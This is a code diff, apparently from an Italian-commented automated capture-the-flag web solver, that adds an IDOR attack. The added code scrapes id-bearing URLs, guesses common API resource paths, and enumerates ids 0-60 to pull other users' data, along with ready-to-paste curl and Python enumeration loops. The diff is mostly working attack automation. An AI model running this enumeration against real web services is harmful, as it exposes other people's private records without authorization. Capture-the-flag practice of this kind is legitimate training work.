@@ -1921,10 +1921,50 @@ def attack_ssti(start, inv, got):
     return got
 
 
+_IDOR_NOUNS = ("note", "notes", "user", "users", "item", "items", "post", "posts",
+               "order", "orders", "profile", "account", "file", "files", "doc", "docs",
+               "message", "messages", "msg", "product", "products", "card", "nft",
+               "comment", "comments", "ticket", "invoice", "report", "paste", "download")
+
+def attack_idor(start, pages, got):
+    """IDOR / enumerazione id su una risorsa: trova pattern '/<risorsa>/<numero>' nei
+    link e nel JS gia' visti e prova nomi di risorsa comuni (anche sotto /api/), poi
+    scorre gli id cercando i dati ALTRUI con la flag. Classe note/paste/profili per id
+    (es. una API /api/note/<id> enumerabile)."""
+    grab = _grab(got)
+    blob = "\n".join((b or "") for _, b in SEEN) + \
+           "\n" + "\n".join((p.get("body") or "") for p in (pages or []))
+    templates = set()
+    for pref, _n in re.findall(
+            r'((?:https?://[\w.:-]+)?(?:/[A-Za-z_][\w-]*)+/)(\d{1,7})(?![\w])', blob):
+        templates.add(urllib.parse.urljoin(start, pref) + "{}")
+    for pre in ("api/", "api/v1/", "", "rest/"):
+        for n in _IDOR_NOUNS:
+            templates.add(urllib.parse.urljoin(start, pre + n + "/") + "{}")
+    budget = [320]
+    for t in sorted(templates):
+        alive = 0
+        for i in range(0, 61):
+            if budget[0] <= 0:
+                return got
+            budget[0] -= 1
+            s, hh, bb, _ = http(t.format(i), note=f"idor {t.format('N')}")
+            if s and s < 400:
+                alive += 1
+                _scan_resp(grab, bb, hh, f"idor {t.format(i)}")
+                if got:
+                    return got
+            if i >= 4 and alive == 0:          # risorsa inesistente: non insisto
+                break
+    return got
+
+
 def _auto_solve(start, inv, pages, got):
     """Lancia gli attacchi per tecnica sull'inventario, si ferma alla prima flag."""
     vprint("-- Attacchi automatici (per tecnica, su tutti gli input) --")
     for name, fn in (("access control / elevazione", lambda: attack_elevate(start, inv, got)),
+                     ("IDOR / enumerazione id (/api/note/<id>, /user/<id>, ...)",
+                      lambda: attack_idor(start, pages, got)),
                      ("sessione firmata (Rack/Flask/Rails): cracca secret + forgia",
                       lambda: attack_signed_cookie(start, got)),
                      ("cookie numerico/timestamp -> 0 (sblocco)",
@@ -2766,6 +2806,17 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
                      "scarica i .js linkati e leggili: la password/flag e' spesso li'"],
             "chrome": chrome})
 
+    alts.append({"t": "IDOR / API: id enumerabili (/api/note/<id>, /user/<id>)",
+        "term": [f"for i in $(seq 0 60); do curl -s '{base}api/note/'$i; done "
+                 "| grep -aoE 'flag\\{{[^}}]*\\}}'",
+                 f"prova anche:  {base}api/user/<id> , {base}note/<id> , {base}?id=<id>"],
+        "py": ["import urllib.request as U",
+               "for i in range(0, 80):",
+               f"    b = U.urlopen('{base}api/note/%d' % i).read().decode('utf-8','replace')",
+               "    if 'flag{' in b: print(b); break"],
+        "run": lambda got: attack_idor(start, pages, got),
+        "chrome": ["Network: guarda le chiamate /api/... e cambia l'id nell'URL"]})
+
     allck = [n for n, _ in inv["cookies"] if not _SESS_CK.match(n)] + list(inv["jsck"])
     if allck:
         n = allck[0]
@@ -2977,6 +3028,13 @@ def _alternatives(url, inv, frags, cand=None, pages=None):
 _CMD0 = ("curl", "./solver", "echo", "for", "grep", "python3", "base64", "mount", "find")
 
 
+def _short_cmd(cmd):
+    """Accorcia cookie/JWT lunghi nei comandi mostrati (l'intero resta in 't')."""
+    cmd = re.sub(r"(Cookie:\s*[\w.-]+=)[^'\" ]{20,}", r"\1…", cmd)
+    cmd = re.sub(r"(eyJ[\w-]{6})[\w-]{20,}", r"\1…", cmd)
+    return cmd
+
+
 def _print_alt(i, a):
     """Passi dell'alternativa scelta: Terminale e Chrome DevTools, pronti da incollare."""
     print(f"\n--- {i}) {a['t']} ---")
@@ -3177,9 +3235,9 @@ def _guided_try(i, a):
     print(f"\n  nessuna flag da questa pista ({_LIVE_N[0]} richieste; vedile tutte con 't', "
           "salvale con 's').")
     if tried and not a.get("steps"):     # sulla pista guidata (steps) il dump confonde: lo salto
-        print("  Ultimi comandi reali tentati (copia-incolla, adattali a mano):")
-        for note, cmd in tried[-5:]:
-            print(f"    $ {cmd}")
+        print("  Ultimi comandi (cookie/token accorciati; interi con 't'):")
+        for note, cmd in tried[-3:]:
+            print(f"    $ {_short_cmd(cmd)}")
     print("  Guida passo-passo:" if a.get("steps") else "  Se non basta, ecco i passi manuali:")
     _print_alt(i, a)
 
